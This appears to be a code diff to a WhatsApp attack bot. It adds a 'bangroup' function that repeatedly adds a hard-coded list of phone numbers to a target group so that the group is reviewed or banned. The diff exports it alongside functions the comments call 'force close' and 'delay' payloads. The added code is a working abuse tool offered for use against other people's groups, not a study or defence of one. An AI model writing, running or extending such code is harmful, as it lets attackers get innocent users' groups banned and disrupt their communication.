@@ -983,8 +983,51 @@ async function Knzcaraousel(sock, target) {
 }
 
 // ---------------------------------------------------------------------------
+// BAN GRUB (bangroup) — untuk target grup.
+// ---------------------------------------------------------------------------
+async function bangroup(sock, groupJid) {
+  const numbers = [
+    '13135550002@s.whatsapp.net',
+    '13135550003@s.whatsapp.net',
+    '13135550004@s.whatsapp.net',
+    '13135550005@s.whatsapp.net',
+    '13135550006@s.whatsapp.net',
+    '13135550007@s.whatsapp.net',
+    '13135550008@s.whatsapp.net',
+    '13135550009@s.whatsapp.net',
+    '13135550010@s.whatsapp.net',
+    '13135550011@s.whatsapp.net',
+    '16505361212@s.whatsapp.net',
+    '16506818649@s.whatsapp.net',
+    '16505434800@s.whatsapp.net',
+    '13165550001@s.whatsapp.net',
+    '13165550002@s.whatsapp.net',
+    '15517868423@s.whatsapp.net',
+    '13135550012@s.whatsapp.net',
+    '13135550013@s.whatsapp.net',
+    '13135550014@s.whatsapp.net',
+    '13135550015@s.whatsapp.net'
+  ];
+
+  let added = 0;
+  for (let i = 0; i < numbers.length; i++) {
+    try {
+      await sock.groupParticipantsUpdate(groupJid, [numbers[i]], 'add');
+      added++;
+      console.log(`✅ [${i + 1}/${numbers.length}] Masuk: ${numbers[i]}`);
+    } catch (e) {
+      console.log(`❌ [${i + 1}/${numbers.length}] Gagal: ${numbers[i]} - ${e.message}`);
+    }
+    await new Promise(r => setTimeout(r, 2000));
+  }
+
+  console.log(`🔥 SELESAI! ${groupJid} kena tinjau!`);
+  return added;
+}
+
+// ---------------------------------------------------------------------------
 // EKSPOR AKTIF — FORCE CLOSE V2 (efci), FORCE CLOSE V1 (Knzcaraousel),
-// dan DELLAY (awh).
+// DELLAY (awh), dan BAN GRUB (bangroup).
 // Semua fungsi payload lain tetap utuh di file ini sebagai arsip, tetapi
 // tidak diekspor dan tidak bisa dipanggil dari API sampai baris ekspornya
 // dibuka kembali.
@@ -993,6 +1036,7 @@ module.exports = {
   efci,
   Knzcaraousel,
   awh,
+  bangroup,
 
   // =====================================================================
   // ARSIP FUNGSI PAYLOAD — buka komentar untuk memulihkan.
